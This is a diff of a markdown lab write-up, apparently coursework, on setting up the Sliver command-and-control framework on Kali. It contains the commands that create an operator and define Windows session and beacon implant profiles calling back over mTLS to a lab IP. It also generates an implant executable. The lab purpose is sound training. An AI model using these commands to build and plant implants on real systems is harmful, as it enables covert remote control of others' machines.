@@ -1,5 +1,5 @@
 ## Working with Sliver
-### Starting Sliver
+## Starting Sliver
 * Install Sliver with `sudo apt install sliver` on your Kali box
 * Start Sliver with `sliver-server` 
 ### Deliverable 1.1
@@ -7,7 +7,10 @@
 * gRPC is a modern open source high performance Remote Procedure Call (RPC) framework that can run in any environment. It can efficiently connect services in and across data centers with pluggable support for load balancing, tracing, health checking and authentication. It is also applicable in last mile of distributed computing to connect devices, mobile applications and browsers to backend services.
   * Source: https://grpc.io/
 * ![{8F339BF3-7797-40F2-8800-93D36B4D81C0}](https://github.com/user-attachments/assets/e0e879c6-ed29-411a-b8cb-7e7aa8acb49b)
-### New Client
+## New Client
+```
+new-operator -n erik -l 192.168.56.50
+```
 ## Creating and Using Implants
 ```
 profiles new --mtls 192.168.56.50 --format exe --os windows --arch amd64 windows-session
@@ -28,7 +31,7 @@ profiles new beacon --mtls 192.168.56.50 --format exe --seconds 5 --jitter 3 --o
   * windows-beacon: the name used for this profile (it could be anything of your choice)
 ### Deliverable 2.1
 * ![{605F3FA5-F917-456D-A452-AC8B1B00EED1}](https://github.com/user-attachments/assets/2fc4abc0-6f7f-46ec-9ea6-9427b41f3af0)
-### Generating Implants & Starting a Web Server
+## Generating Implants & Starting a Web Server
 ```
 profiles generate --save ~/Public/imp1.exe windows-session
 ```
